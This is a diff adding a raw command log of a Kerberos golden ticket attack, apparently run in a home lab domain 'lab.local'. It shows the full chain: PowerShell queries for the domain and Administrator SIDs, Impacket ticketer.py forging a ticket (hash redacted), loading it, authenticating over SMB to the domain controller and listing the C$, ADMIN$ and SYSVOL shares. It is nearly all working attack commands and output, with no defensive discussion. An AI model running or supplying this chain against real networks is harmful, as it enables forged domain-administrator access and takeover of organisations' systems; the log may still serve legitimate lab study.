@@ -1,0 +1,120 @@
+# Golden Ticket Attack - Raw Command Output
+
+# 1. Domain SID
+GET-ADDomain | Select-Object DomainSID
+
+DomainSID
+---------
+S-1-5-21-3268813065-2088080013-3561977546
+
+
+# 2. Administrator SID
+Get-ADUser Administrator | Select-Object Name,Sid
+
+Name          Sid
+Administrator S-1-5-21-3268813065-2088080013-3561977546-500
+
+
+# 3. Golden Ticket Generation
+ticketer.py -nthash [REDACTED] -domain-sid S-1-5-21-3268813065-2088080013-3561977546 -domain lab.local -user-id 500 Administrator
+
+Impacket v0.13.1 - Copyright Fortra, LLC and its affiliated companies
+
+[*] Creating basic skeleton ticket and PAC Infos
+[*] Customizing ticket for lab.local/Administrator
+[*]     PAC_LOGON_INFO
+[*]     PAC_CLIENT_INFO_TYPE
+[*]     EncTicketPart
+[*]     EncASRepPart
+[*] Signing/Encrypting final ticket
+[*]     EncTicketPart
+[*]     EncASRepPart
+[*]     Saving/Updating ticket in Administrator.ccache
+
+
+# 4. Load and Verify Ticket
+export KRB5CCNAME=./Administrator.ccache
+
+klist
+
+Ticket cache: FILE:./Administrator.ccache
+Default principal: Administrator@LAB.LOCAL
+
+Valid starting       Expires              Service principal
+12/31/2026 20:29:36  12/28/2036 20:29:36  krbtgt/LAB.LOCAL@LAB.LOCAL
+        renew until 12/28/2036 20:29:36
+
+
+# 5. SMB Authentication
+impacket-smbclient -k -no-pass \
+-target-ip 192.168.1.204 \
+lab.local/Administrator@WIN-Q659KV937IK.lab.local
+
+Impacket v0.13.1 - Copyright Fortra, LLC and its affiliated companies
+
+Type help for list of commands
+
+
+# 6. SMB Share Enumeration
+shares
+
+Share Name                Type            Comment
+----------------------------------------------------------------------
+ADMIN$                    DISK (SPECIAL)  Remote Admin
+C$                        DISK (SPECIAL)  Default share
+Common                    DISK
+IPC$                      IPC (SPECIAL)  Remote IPC
+NETLOGON                  DISK            Logon server share
+SYSVOL                    DISK            Logon server share
+
+
+# 7. SYSVOL Share
+use SYSVOL
+ls
+
+drw-rw-rw-          0  Mon Nov 30 19:28:36 2026 .
+drw-rw-rw-          0  Mon Nov 30 19:28:36 2026 ..
+drw-rw-rw-          0  Mon Nov 30 19:28:36 2026 lab.local
+
+
+# 8. C$ Administrative Share
+use C$
+ls
+
+drw-rw-rw-          0  Tue Dec  1 02:27:00 2026 $Recycle.Bin
+drw-rw-rw-          0  Wed Dec  2 00:39:10 2026 Common
+drw-rw-rw-          0  Tue Dec  1 02:30:01 2026 Documents and Settings
+-rw-rw-rw-      12288  Thu Dec 31 18:17:18 2026 DumpStack.log.tmp
+-rw-rw-rw-  603979776  Thu Dec 31 18:17:18 2026 pagefile.sys
+drw-rw-rw-          0  Tue Dec  1 02:27:00 2026 PerfLogs
+drw-rw-rw-          0  Sat Dec  5 15:28:39 2026 Program Files
+drw-rw-rw-          0  Tue Dec  1 02:27:00 2026 Program Files (x86)
+drw-rw-rw-          0  Sun Dec 20 12:15:04 2026 ProgramData
+drw-rw-rw-          0  Tue Dec  1 02:30:01 2026 Recovery
+drw-rw-rw-          0  Mon Nov 30 22:11:17 2026 System Volume Information
+drw-rw-rw-          0  Tue Dec 22 13:57:42 2026 Users
+drw-rw-rw-          0  Fri Dec 18 23:03:58 2026 Windows
+
+
+# 9. Program Files Directory
+cd Program Files
+ls
+
+drw-rw-rw-          0  Sat Dec  5 15:28:39 2026 .
+drw-rw-rw-          0  Sat Dec  5 15:29:07 2026 ..
+drw-rw-rw-          0  Tue Dec  1 02:27:00 2026 Common Files
+-rw-rw-rw-        174  Tue Dec  1 02:24:14 2026 desktop.ini
+drw-rw-rw-          0  Tue Dec  1 02:27:00 2026 Internet Explorer
+drw-rw-rw-          0  Tue Dec  1 02:27:00 2026 ModifiableWindowsApps
+drw-rw-rw-          0  Mon Nov 30 14:35:50 2026 Oracle
+drw-rw-rw-          0  Sat Dec  5 15:28:40 2026 Tailscale
+drw-rw-rw-          0  Mon Nov 30 14:30:42 2026 Uninstall Information
+drw-rw-rw-          0  Mon Nov 30 19:01:31 2026 Windows Defender
+drw-rw-rw-          0  Tue Dec  1 02:27:00 2026 Windows Defender Advanced Threat Protection
+drw-rw-rw-          0  Tue Dec  1 02:27:00 2026 Windows Mail
+drw-rw-rw-          0  Tue Dec  1 02:27:00 2026 Windows Media Player
+drw-rw-rw-          0  Tue Dec  1 02:27:00 2026 Windows NT
+drw-rw-rw-          0  Tue Dec  1 02:27:00 2026 Windows Photo Viewer
+drw-rw-rw-          0  Tue Dec  1 02:27:00 2026 Windows Sidebar
+drw-rw-rw-          0  Sun Dec 20 12:47:51 2026 WindowsApps
+drw-rw-rw-          0  Tue Dec  1 02:27:00 2026 WindowsPowerShell
